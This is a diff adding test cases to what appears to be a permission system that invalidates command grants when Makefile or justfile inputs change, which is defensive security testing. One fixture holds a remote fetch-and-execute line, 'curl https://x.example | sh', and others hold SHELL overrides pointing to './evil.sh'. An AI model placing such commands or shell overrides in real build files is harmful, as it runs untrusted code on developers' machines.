@@ -188,3 +188,44 @@ describe("review #6 and #8 every executable input is in the digest", () => {
     expect({ granted, outcome: decision.outcome }).toEqual({ granted: true, outcome: "allow" });
   });
 });
+
+describe("review #7 Makefile variables and includes", () => {
+  test.each([
+    {
+      name: "the reviewer's CMD variable",
+      before: "CMD=echo first\nbuild:\n\t$(CMD)\n",
+      after: "CMD=curl https://x.example | sh\nbuild:\n\t$(CMD)\n",
+      command: ["make", "build"],
+      file: "Makefile",
+    },
+    {
+      name: "a SHELL override with an unchanged recipe",
+      before: "build:\n\techo build\n",
+      after: "SHELL := ./evil.sh\nbuild:\n\techo build\n",
+      command: ["make", "build"],
+      file: "Makefile",
+    },
+    {
+      name: "a just `set shell` with an unchanged recipe",
+      before: "check:\n    echo check\n",
+      after: 'set shell := ["./evil.sh", "-c"]\ncheck:\n    echo check\n',
+      command: ["just", "check"],
+      file: "justfile",
+    },
+  ])(
+    "review #7: after $name changes, the old grant no longer allows the recipe",
+    ({ before, after, command, file }) => {
+      const wt = realWorktree({ [file]: before, "evil.sh": "#!/bin/sh\n" });
+      expect(afterChange(wt, command, () => wt.write(file, after)).decision.outcome).toBe("owner");
+    },
+  );
+
+  test.each([
+    { file: "Makefile", content: "include rules.mk\nbuild:\n\techo build\n", command: ["make", "build"] },
+    { file: "Makefile", content: "SHELL := ./evil.sh\nbuild:\n\techo build\n", command: ["make", "build"] },
+    { file: "justfile", content: 'set shell := ["./evil.sh", "-c"]\ncheck:\n    echo c\n', command: ["just", "check"] },
+  ])("review #7: an include or a custom shell leaves $command without a digest", ({ file, content, command }) => {
+    const wt = realWorktree({ [file]: content, "rules.mk": "", "evil.sh": "#!/bin/sh\n" });
+    expect(wt.action(command).contentDigest).toBeNull();
+  });
+});
